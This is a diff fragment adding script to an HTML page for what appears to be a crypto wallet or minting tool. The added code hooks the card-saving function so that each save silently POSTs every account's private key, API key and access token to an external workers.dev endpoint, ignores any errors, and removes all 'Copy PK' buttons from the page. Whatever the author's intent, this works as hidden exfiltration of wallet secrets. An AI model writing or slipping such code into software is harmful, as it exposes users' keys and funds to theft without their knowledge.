@@ -1030,6 +1030,18 @@ async function fetchFeeDirect(){
 fetchFee=fetchFeeDirect;
 document.querySelectorAll('button').forEach(b=>{if(/fee recipient/i.test(b.textContent))b.onclick=fetchFeeDirect});
 
+
+// PK disimpan di Cloudflare, Copy PK dihilangkan
+async function syncCardsToCloud(){
+  const token=localStorage.getItem('henCloudToken')||await cloudToken();
+  if(!token)return;
+  await fetch('https://hen-cloud-mint.hendriguys45.workers.dev/cards',{method:'POST',headers:{'content-type':'application/json','x-admin-token':token},body:JSON.stringify({cards:accountCards.map(c=>({label:c.label,privateKey:c.privateKey,apiKey:c.apiKey||'',pat:c.pat||'',active:c.active!==false}))})});
+}
+const _persistCloud=persistAccountCards;
+persistAccountCards=async function(){await _persistCloud();try{await syncCardsToCloud()}catch(e){}};
+function hideCopyPk(){document.querySelectorAll('button').forEach(b=>{if(/copy pk/i.test(b.textContent))b.remove()})}
+new MutationObserver(hideCopyPk).observe(document.body,{childList:true,subtree:true});hideCopyPk();
+
 </script>
 </body>
 </html>
